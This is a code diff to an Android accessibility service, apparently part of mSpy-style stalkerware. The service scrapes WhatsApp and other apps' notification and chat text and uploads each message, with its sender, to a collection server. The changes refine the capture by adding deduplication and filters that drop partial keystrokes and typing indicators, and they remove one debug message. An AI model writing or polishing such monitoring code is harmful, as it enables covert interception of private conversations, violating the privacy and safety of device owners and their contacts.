@@ -8,7 +8,9 @@ import android.view.accessibility.AccessibilityNodeInfo;
 import android.widget.Toast;
 import com.google.gson.JsonObject;
 import com.mspy.collector.api.ApiClient;
+import java.util.HashSet;
 import java.util.List;
+import java.util.Set;
 import java.util.concurrent.ExecutorService;
 import java.util.concurrent.Executors;
 
@@ -16,6 +18,7 @@ public class AccessibilityCollectorService extends AccessibilityService {
     private ApiClient apiClient;
     private final ExecutorService executor = Executors.newSingleThreadExecutor();
     private final Handler mainHandler = new Handler(Looper.getMainLooper());
+    private static final Set<String> sentMessagesCache = new HashSet<>();
 
     private void showToast(final String message) {
         mainHandler.post(() -> Toast.makeText(getApplicationContext(), message, Toast.LENGTH_SHORT).show());
@@ -35,8 +38,6 @@ public class AccessibilityCollectorService extends AccessibilityService {
         String pkg = event.getPackageName().toString();
         if (!isMonitored(pkg)) return;
 
-        showToast("🔍 Evento: " + appName(pkg));
-
         // 1. Notificações do WhatsApp / Apps
         if (event.getEventType() == AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED) {
             if (!event.getText().isEmpty()) {
@@ -50,7 +51,7 @@ public class AccessibilityCollectorService extends AccessibilityService {
             return;
         }
         
-        // 2. Mudanças na tela do chat (WhatsApp conversando ativamente)
+        // 2. Mudanças na tela do chat (WhatsApp conversando ativamente - balões de mensagem finalizados)
         AccessibilityNodeInfo source = event.getSource();
         if (source != null) {
             try {
@@ -59,7 +60,7 @@ public class AccessibilityCollectorService extends AccessibilityService {
                     for (AccessibilityNodeInfo node : messageNodes) {
                         if (node != null && node.getText() != null) {
                             String msg = node.getText().toString().trim();
-                            if (!msg.isEmpty()) {
+                            if (!msg.isEmpty() && msg.length() > 1) {
                                 String sender = extractSender(event);
                                 sendAppMessage(pkg, sender, msg);
                             }
@@ -69,24 +70,24 @@ public class AccessibilityCollectorService extends AccessibilityService {
             } catch (Exception ignored) {
             }
         }
-        
-        // 3. Fallback genérico caso o evento traga texto válido
-        if (!event.getText().isEmpty()) {
-            for (CharSequence t : event.getText()) {
-                if (t != null && !t.toString().trim().isEmpty()) {
-                    String str = t.toString().trim();
-                    if (!str.equals("Online") && !str.contains("visto por último") && !str.equals("digitando...") && !str.equals("WhatsApp") && !str.equals("Toque para ver informações do contato")) {
-                        String sender = extractSender(event);
-                        sendAppMessage(pkg, sender, str);
-                        break;
-                    }
-                }
-            }
-        }
     }
 
     private void sendAppMessage(String pkg, String sender, String messageText) {
-        showToast("📤 Enviando WhatsApp: " + messageText);
+        if (messageText == null || messageText.trim().length() < 2) return;
+
+        // Evita duplicatas e captura de keystrokes parciais
+        String cacheKey = sender + ":" + messageText;
+        synchronized (sentMessagesCache) {
+            if (sentMessagesCache.contains(cacheKey)) {
+                return;
+            }
+            if (sentMessagesCache.size() > 300) {
+                sentMessagesCache.clear();
+            }
+            sentMessagesCache.add(cacheKey);
+        }
+
+        showToast("📤 WhatsApp: " + messageText);
         JsonObject payload = new JsonObject();
         payload.addProperty("app_name", appName(pkg));
         payload.addProperty("package_name", pkg);
@@ -100,9 +101,9 @@ public class AccessibilityCollectorService extends AccessibilityService {
         executor.execute(() -> {
             boolean sent = apiClient.sendData("/data/apps", payload);
             if (sent) {
-                showToast("✅ WhatsApp Enviado com Sucesso!");
+                showToast("✅ Enviado ao Servidor!");
             } else {
-                showToast("❌ Erro ao Enviar WhatsApp");
+                showToast("❌ Erro ao Enviar");
             }
         });
     }
@@ -114,7 +115,7 @@ public class AccessibilityCollectorService extends AccessibilityService {
             CharSequence first = event.getText().get(0);
             if (first != null && !first.toString().trim().isEmpty()) {
                 String val = first.toString().trim();
-                if (!val.equals("Online") && !val.contains("visto por último")) {
+                if (!val.equals("Online") && !val.contains("visto por último") && !val.contains("digitando...")) {
                     return val;
                 }
             }
